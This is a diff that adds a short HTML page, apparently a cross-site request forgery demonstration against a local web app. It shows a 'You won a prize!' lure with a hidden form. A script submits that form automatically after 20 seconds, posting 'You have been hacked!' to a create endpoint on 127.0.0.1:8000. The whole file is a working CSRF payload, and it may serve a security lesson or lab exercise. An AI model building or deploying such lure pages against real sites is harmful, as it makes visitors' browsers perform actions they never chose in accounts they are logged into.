@@ -1,0 +1,17 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<body>
+    <h1>You won a prize!</h1>
+    <form action="http://127.0.0.1:8000/create/" method="POST">
+        <input type="hidden" name="title" value="You have been hacked!">
+    </form>
+</body>
+
+<script>
+    setTimeout(function () {
+        document.forms[0].submit()
+    }, 20000);
+</script>
+
+</html>
